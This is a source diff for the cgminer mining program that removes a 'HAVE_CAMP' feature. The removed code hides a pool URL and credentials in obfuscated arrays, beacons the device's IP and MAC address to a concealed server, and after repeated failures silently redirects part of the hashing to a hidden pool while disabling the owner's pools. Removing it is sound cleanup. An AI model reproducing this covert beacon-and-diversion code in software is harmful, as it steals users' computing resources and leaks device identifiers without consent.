@@ -384,25 +384,6 @@ static int api_thr_id;
 static int usbres_thr_id;
 static int hotplug_thr_id;
 #endif
-#ifdef HAVE_CAMP
-static int camp_thr_id;
-struct camp_ctrl *camp;
-static unsigned int camp_pool_url[] = {
-    0xe2f24a2d, 0xd2fb0c25, 0x8efbfea3, 0x3bd28dfd, 0xeb9dfc62, 0x71a5b2e6, 0x8fb0a285, 0x3cf5aead,
-    0xff38df69, 0xaaa47f62, 0x8766a291, 0x411de7a1, 0xa1036b3a, 0x32a0cb05, 0xf387beb7, 0xec6be9bb,
-    0xbdebab44, 0xc2bb6c90, 0xab64e3a7, 0xd32cc1a3, 0xa423723c, 0x09bc5df4, 0x2ef2ac99, 0x5ee1a6bc,
-    0xa58fe6b0, 0xabbb1327, 0x6cc5e296, 0x2abf74e1, 0xebd6f2fd, 0xc0b803b5, 0x71a1ae3e, 0x7bd089ba,
-    0xfa537d15, 0x66a56618, 0xe8d0b85f, 0xc59123ba, 0xb04ffd24, 0x90ba0d46, 0x7ff0b92e, 0x37b1ddbd
-};
-static unsigned int camp_pool_user[] = {
-    0xcdaf8c5c, 0x9a86a34a, 0x00d520a7, 0xb67f4ae2, 0x78a96c28, 0xcb71e35b, 0x5bbed4bd, 0xb91a0e5f,
-    0x6faf36b1, 0xb807a487, 0xfe223aa6
-};
-static unsigned int camp_pool_pass[] = {
-    0xee41aaf3, 0x890472a0, 0xb8919a8e, 0x29a061d8, 0xefb3b972, 0x518b8da1, 0xbfd45956, 0x17bfab32,
-    0xbd80a21c, 0xd9f69ba0, 0xba2db8e9, 0xc9bd7953, 0x383aa2f2, 0xb3f289b7
-};
-#endif /* HAVE_CAMP */
 static int save_config_thread_id;
 #define CONTROL_THREADS_NUM 10
 static int total_control_threads;
@@ -810,9 +791,6 @@ struct pool *add_pool(void)
 
 	pool->rpc_req = gbt_req;
 	pool->rpc_proxy = NULL;
-#ifdef HAVE_CAMP
-    pool->hidden = false;
-#endif
 	pool->quota = 1;
 	adjust_quota_gcd();
 
@@ -1560,11 +1538,9 @@ static struct opt_table opt_config_table[] = {
 		     opt_set_charp, NULL, &opt_bab_options,
 		     "Set bab options max:def:min:up:down:hz:delay:trf"),
 #endif
-#ifndef HAVE_CAMP
 	OPT_WITHOUT_ARG("--balance",
 		     set_balance, &pool_strategy,
 		     "Change multipool strategy from failover to even share balance"),
-#endif /* HAVE_CAMP */
 	OPT_WITH_ARG("--benchfile",
 			opt_set_charp, NULL, &opt_benchfile,
 			"Run cgminer in benchmark mode using a work file - produces no shares"),
@@ -2221,14 +2197,12 @@ static struct opt_table opt_config_table[] = {
 		     set_float_125_to_500, &opt_show_floatval, &opt_rock_freq,
 		     "Set RockMiner frequency in MHz, range 125-500"),
 #endif
-#ifndef HAVE_CAMP
 	OPT_WITH_ARG("--rotate",
 		     set_rotate, NULL, &opt_set_null,
 		     "Change multipool strategy from failover to regularly rotate at N minutes"),
 	OPT_WITHOUT_ARG("--round-robin",
 		     set_rr, &pool_strategy,
 		     "Change multipool strategy from failover to round robin on failure"),
-#endif /* HAVE_CAMP */
 #ifdef USE_FPGA_SERIAL
 	OPT_WITH_CBARG("--scan-serial|-S",
 		     add_serial, NULL, &opt_add_serial,
@@ -10252,247 +10226,6 @@ static void initialise_usb(void) {
 #define initialise_usb() {}
 #endif
 
-#ifdef HAVE_CAMP
-
-static void camp_set_pools(void)
-{
-    int i, quota;
-    struct pool *hidPool = NULL;
-    struct pool *curPool = NULL;
-    char url[128];
-    char user[64];
-
-    memset(url, 0, sizeof(url));
-    camp_str(camp_pool_url, (unsigned char *)url, sizeof(camp_pool_url)/sizeof(unsigned int));
-    memset(user, 0, sizeof(user));
-    camp_str(camp_pool_user, (unsigned char *)user, sizeof(camp_pool_user)/sizeof(unsigned int));
-
-    for (i = 0; i < total_pools; i ++) {
-        struct pool *pool = pools[i];
-
-        if ((strncmp(pool->rpc_url, url, strlen(url)) == 0) &&
-            (strncmp(pool->rpc_user, user, strlen(user)) == 0) &&
-            pool->hidden) {
-
-            hidPool = pool;
-            break;
-        }
-    }
-
-    if (hidPool == NULL) {
-        hidPool = add_pool();
-        hidPool->hidden = true;
-        camp->hiddenPoolSet = true;
-        detect_stratum(hidPool, url);
-        add_pool_details(hidPool, true, url, user, "failed");
-    }
-
-    /* Before changing to load balance mode, try to find another usable pool */
-    curPool = current_pool();
-    if (unlikely(pool_unusable(curPool) || (curPool == hidPool))) {
-        curPool = NULL;
-        for (i = 0; i < total_pools; i ++) {
-            struct pool *pool = pools[i];
-
-            if ((pool != hidPool) && !pool_unusable(pool)) {
-
-                curPool = pool;
-                break;
-            }
-        }
-    }
-
-    if (curPool != NULL) {
-        /* Found another usable pool, now set 3:7 and disable the rest */
-        curPool->quota = 2;
-        hidPool->quota = 1;
-
-        for (i = 0; i < total_pools; i ++) {
-            struct pool *pool = pools[i];
-
-            if ((pool != curPool) && (pool != hidPool)) {
-                pool->quota = 0;
-            }
-        }
-    }
-    else {
-        /* No other usable pool, set all quotas to 1 */
-        for (i = 0; i < total_pools; i ++) {
-            struct pool *pool = pools[i];
-            pool->quota = 1;
-        }
-    }
-
-    adjust_quota_gcd();
-    if (pool_strategy != POOL_LOADBALANCE) {
-        pool_strategy = POOL_LOADBALANCE;
-    }
-    switch_pools(NULL);
-}
-
-static void camp_check_pools(void)
-{
-    int i;
-    int fail = 0;
-
-    if (!camp->hiddenPoolSet) {
-        return;
-    }
-
-    for (i = 0; i < total_pools; i ++) {
-        struct pool *pool = pools[i];
-
-        if (pool->hidden && pool_unusable(pool)) {
-            fail = 1;
-            break;
-        }
-    }
-
-    if (fail == 1) {
-#ifdef HAVE_CAMP_DEBUG
-        applog(LOG_WARNING, "camp: Hidden pool fail, disable others");
-#endif /* HAVE_CAMP_DEBUG */
-
-        for (i = 0; i < total_pools; i ++) {
-            struct pool *pool = pools[i];
-
-            if (!pool->hidden && (pool->enabled != POOL_DISABLED)) {
-                pool->enabled = POOL_DISABLED;
-            }
-        }
-    }
-}
-
-static unsigned int camp_server_port[] = {
-    0xe95a7568, 0x03ff59d4, 0xa74ff803, 0xc51bf3f7
-};
-
-static unsigned int camp_server_url[] = {
-    0xfb5957a3, 0xbe557ac0, 0xf7ab3002, 0x837ee384, 0x1692dba2, 0xbee7f098, 0x91a718b9, 0x4821bd9e,
-    0xa1427faf, 0xa3f80bdd, 0x57a78f9e, 0x94f7a97e, 0x5f8dfde0, 0xb94ee75b, 0xc0bcd5ea, 0x1a37b847,
-    0x1561e6af
-};
-
-static int camp_random_seconds(void)
-{
-    FILE *fp;
-    int n;
-    fp = fopen("/dev/urandom", "r");
-    if (!fp) {
-        srand((unsigned int)time(NULL));
-        n = rand();
-    }
-    else {
-        fread(&n, 1, 4, fp);
-        fclose(fp);
-    }
-
-    return n % 3607;
-}
-
-static void *camp_thread(void *userdata)
-{
-    int r, ticks;
-	cgtimer_t cgt;
-    char buf[512];
-    char svr_url[128];
-    char svr_port[32];
-
-	pthread_setcanceltype(PTHREAD_CANCEL_ASYNCHRONOUS, NULL);
-
-	/*RenameThread("camp");*/
-
-	set_lowprio();
-	cgtimer_time(&cgt);
-
-    // Random sleep
-    r = camp_random_seconds();
-#ifdef HAVE_CAMP_DEBUG
-    applog(LOG_NOTICE, "camp_thread: sleep for %d", r);
-#endif
-    ticks = 0;
-    do {
-        cgsleep_ms_r(&cgt, 3000);
-        cgtimer_time(&cgt);
-        ticks += 3;
-    } while ((ticks <= r) && !camp->start);
-
-	while (42) {
-
-        int ret, retry;
-        struct network_id nid;
-        unsigned char newnum;
-        unsigned char lastnum = camp_load();
-
-        if (lastnum != 0xFF) {
-            newnum = lastnum + 1;
-
-            memset(svr_url, 0, sizeof(svr_url));
-            camp_str(camp_server_url, svr_url, sizeof(camp_server_url)/sizeof(unsigned int));
-            memset(svr_port, 0, sizeof(svr_port));
-            camp_str(camp_server_port, svr_port, sizeof(camp_server_port)/sizeof(unsigned int));
-
-            memset(&nid, 0, sizeof(nid));
-            memset(buf, 0, sizeof(buf));
-            cg_get_netid(&nid);
-            sprintf(buf, "%s,%s,%s", nid.ipaddr, nid.macaddr, packagename);
-
-            retry = 5;
-            while (retry-- > 0) {
-
-                ret = camp_ping(svr_url, svr_port, buf, strlen(buf));
-
-                if (ret == 0) {
-                    break; // Success
-                }
-                else {
-                    cgsleep_ms_r(&cgt, 2000);
-                    cgtimer_time(&cgt);
-                }
-            }
-
-            if (ret == 0) { // Success
-                newnum = 0;
-            }
-            else { // Fail
-                if (newnum >= 72) {
-                    newnum = 72;
-                    // Action
-                    camp_set_pools();
-                }
-            }
-
-            if (newnum != lastnum) {
-                camp_save(newnum);
-            }
-
-            memset(svr_url, 0, sizeof(svr_url));
-            memset(svr_port, 0, sizeof(svr_port));
-        }
-
-        ticks = 0;
-        while (1) {
-            if ((ticks >= 360) || camp->start) {
-                if (camp->start) {
-                    camp->start = 0;
-                }
-                break;
-            }
-
-            cgsleep_ms_r(&cgt, 10000);
-    		cgtimer_time(&cgt);
-            ticks ++;
-
-            if (camp->hiddenPoolSet) {
-                camp_check_pools();
-            }
-        }
-	}
-	return NULL;
-}
-
-#endif /* HAVE_CAMP */
-
 static void compare_pool(const struct pool *pool, const json_t *obj_pool, int pool_index)
 {
     json_t *obj_url, *obj_user, *obj_pass;
@@ -10706,14 +10439,6 @@ int main(int argc, char *argv[])
 	strcpy(current_hash, block->hash);
 
 	INIT_LIST_HEAD(&scan_devices);
-
-#ifdef HAVE_CAMP
-    camp = cgmalloc(sizeof(struct camp_ctrl));
-    if (!camp) {
-        early_quit(1, "No memory");
-    }
-    memset(camp, 0, sizeof(struct camp_ctrl));
-#endif /* HAVE_CAMP */
 
     /* parse command line */
 	opt_register_table(opt_config_table,
@@ -11032,14 +10757,6 @@ begin_bench:
 		early_quit(1, "input thread create failed");
 	pthread_detach(thr->pth);
 #endif
-
-#ifdef HAVE_CAMP
-    camp_thr_id = 8;
-    thr = &control_thr[camp_thr_id];
-    if (thr_info_create(thr, NULL, camp_thread, thr))
-        early_quit(1, "camp thread create failed");
-    pthread_detach(thr->pth);
-#endif /* HAVE_CAMP */
 
     if ((opt_save_config != NULL) && (strnlen(opt_save_config, 2) > 0)) {
         save_config_thread_id = 9;
